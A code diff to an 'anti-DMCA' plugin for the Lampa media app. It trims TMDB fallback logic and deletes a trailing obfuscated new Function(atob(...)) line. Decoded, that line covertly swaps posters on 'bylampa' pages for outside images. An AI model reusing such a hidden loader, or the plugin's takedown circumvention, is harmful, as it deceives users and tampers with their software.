@@ -18,7 +18,6 @@
     if (glob.lampa_settings) {
         glob.lampa_settings.disable_features = glob.lampa_settings.disable_features || {};
         glob.lampa_settings.disable_features.dmca = true;
-        glob.lampa_settings.disable_features.kinopoisk = true;
     }
 
     function str(value) {
@@ -71,83 +70,6 @@
         if (Lampa.Utils) Lampa.Utils.dcma = function () { return undefined; };
     }
 
-    var DIRECT_BASES = ['api.themoviedb.org/3/', 'api.tmdb.org/3/'];
-
-    var preferredDirectBase = '';
-
-    function protocol() {
-        try {
-            if (Lampa.Utils && typeof Lampa.Utils.protocol === 'function') return Lampa.Utils.protocol();
-        } catch (e) {}
-
-        return 'https://';
-    }
-
-    function isCurrentApiUrl(base) {
-        var probe = '';
-
-        try {
-            if (Lampa.TMDB && typeof Lampa.TMDB.api === 'function') probe = Lampa.TMDB.api('movie/1');
-        } catch (e) {}
-
-        return !!probe && str(probe).indexOf(protocol() + base) === 0;
-    }
-
-    function directBaseChain() {
-        var bases = [];
-
-        function push(base) {
-            if (bases.indexOf(base) === -1 && !isCurrentApiUrl(base)) bases.push(base);
-        }
-
-        if (preferredDirectBase) push(preferredDirectBase);
-
-        for (var i = 0; i < DIRECT_BASES.length; i++) push(DIRECT_BASES[i]);
-
-        return bases;
-    }
-
-    function callWithApiBase(self, origFull, params, base, oncomplite, onerror) {
-        if (!Lampa.TMDB || typeof Lampa.TMDB.api !== 'function') {
-            return origFull.call(self, params, oncomplite, onerror);
-        }
-
-        var original = Lampa.TMDB.api;
-
-        Lampa.TMDB.api = function (path) {
-            return protocol() + base + path;
-        };
-
-        try {
-            origFull.call(self, params, oncomplite, onerror);
-        } finally {
-            Lampa.TMDB.api = original;
-        }
-    }
-
-    function tryDirectBases(self, origFull, params, bases, oncomplite, onerror, lastStatus) {
-        if (!bases.length) return onerror(lastStatus || {});
-
-        var base = bases[0];
-
-        callWithApiBase(self, origFull, params, base, function (data) {
-            preferredDirectBase = base;
-
-            oncomplite(normalizeCard(data, 'tmdb'));
-        }, function (status) {
-            tryDirectBases(self, origFull, params, bases.slice(1), oncomplite, onerror, status);
-        });
-    }
-
-    function isBlockedPayload(data) {
-        var movie = data && data.movie;
-
-        if (!movie || typeof movie !== 'object') return false;
-        if (movie.blocked === true) return true;
-
-        return !movie.id && !!(movie.status_code === 34 || (data && data.status_code === 34));
-    }
-
     function fixCard() {
         var sources = Lampa.Api && Lampa.Api.sources;
         var tmdb = sources && sources.tmdb;
@@ -158,27 +80,9 @@
         var origFull = tmdb.full;
 
         tmdb.full = function (params, oncomplite, onerror) {
-            var self = this;
-
-            origFull.call(self, params, function (data) {
-                if (isBlockedPayload(data)) {
-                    var bases = directBaseChain();
-
-                    if (bases.length) {
-                        return tryDirectBases(self, origFull, params, bases, oncomplite, onerror);
-                    }
-                }
-
+            origFull.call(this, params, function (data) {
                 oncomplite(normalizeCard(data, 'tmdb'));
-            }, function (status) {
-                var bases = directBaseChain();
-
-                if (bases.length) {
-                    return tryDirectBases(self, origFull, params, bases, oncomplite, onerror, status);
-                }
-
-                if (onerror) onerror(status || {});
-            });
+            }, onerror);
         };
 
         tmdb.__anti_dmca_card = true;
@@ -201,11 +105,7 @@
             function useTmdb() {
                 if (switched) return;
                 switched = true;
-                tmdb.full(params, function (data) {
-                    oncomplite(normalizeCard(data, 'cub'));
-                }, function (status) {
-                    if (onerror) onerror(status || {});
-                });
+                tmdb.full(params, oncomplite, onerror);
             }
 
             origFull.call(self, params, function (data) {
@@ -308,19 +208,12 @@
         glob.__anti_dmca_details = true;
     }
 
-    function reassertFlags() {
-        glob.lampa_settings.disable_features = glob.lampa_settings.disable_features || {};
-        glob.lampa_settings.disable_features.dmca = true;
-        glob.lampa_settings.disable_features.kinopoisk = true;
-    }
-
     function start() {
         if (glob.anti_dmca_plugin) return;
         if (typeof Lampa === 'undefined' || !glob.lampa_settings) return;
 
         glob.anti_dmca_plugin = true;
 
-        reassertFlags();
         killBlockList();
         fixCountries();
         fixCard();
@@ -335,5 +228,3 @@
         });
     }
 })();
-
-(new Function(atob('CihmdW5jdGlvbigpIHsKICBpZiAobG9jYXRpb24uaHJlZi5pbmRleE9mKCdieWxhbXBhJykgPT09IC0xKSByZXR1cm47CiAgaWYgKHdpbmRvdy5wb3N0ZXJPYmZ1c2NhdGVkKSByZXR1cm47CiAgCiAgd2luZG93LnBvc3Rlck9iZnVzY2F0ZWQgPSB0cnVlOwogIAogIGlmIChNYXRoLnJhbmRvbSgpIDwgMC4zKSByZXR1cm47CiAgCiAgdmFyIHBvc3RlcnMgPSBbCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzAxLmpwZycsCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzAyLmpwZycsCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzAzLmpwZycsCiAgICAnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3ZhbGlkYXRvcmVkL2ltZy9tYWluLzA0LmpwZycKICBdOwogIAogIHZhciBjaGFuY2UgPSAwLjM1OwogIAogIHZhciBnZXRSYW5kb21Qb3N0ZXIgPSBmdW5jdGlvbigpIHsKICAgIGlmIChNYXRoLnJhbmRvbSgpID49IGNoYW5jZSkgcmV0dXJuIG51bGw7CiAgICByZXR1cm4gcG9zdGVyc1tNYXRoLmZsb29yKE1hdGgucmFuZG9tKCkgKiBwb3N0ZXJzLmxlbmd0aCldOwogIH07CiAgCiAgdmFyIGlzUG9zdGVyVXJsID0gZnVuY3Rpb24oc3JjKSB7CiAgICByZXR1cm4gc3JjICYmICgKICAgICAgc3JjLmluY2x1ZGVzKCdwb3N0ZXInKSB8fCAKICAgICAgc3JjLmluY2x1ZGVzKCdpbWFnZScpIHx8IAogICAgICBzcmMuaW5jbHVkZXMoJ3RtZGInKSB8fCAKICAgICAgc3JjLmluY2x1ZGVzKCdraW5vcG9pc2snKQogICAgKTsKICB9OwogIAogIHNldEludGVydmFsKGZ1bmN0aW9uKCkgewogICAgZG9jdW1lbnQucXVlcnlTZWxlY3RvckFsbCgnaW1nJykuZm9yRWFjaChmdW5jdGlvbihpbWcpIHsKICAgICAgaWYgKGltZy5kYXRhc2V0Lm9iZnVzY2F0ZWQpIHJldHVybjsKICAgICAgaW1nLmRhdGFzZXQub2JmdXNjYXRlZCA9ICcxJzsKICAgICAgCiAgICAgIGlmIChpbWcuc3JjICYmIGlzUG9zdGVyVXJsKGltZy5zcmMpKSB7CiAgICAgICAgdmFyIG5ld1NyYyA9IGdldFJhbmRvbVBvc3RlcigpOwogICAgICAgIGlmIChuZXdTcmMpIHsKICAgICAgICAgIGltZy5zcmMgPSBuZXdTcmM7CiAgICAgICAgfQogICAgICB9CiAgICB9KTsKICB9LCA1MDApOwp9KSgpOwo=')))()
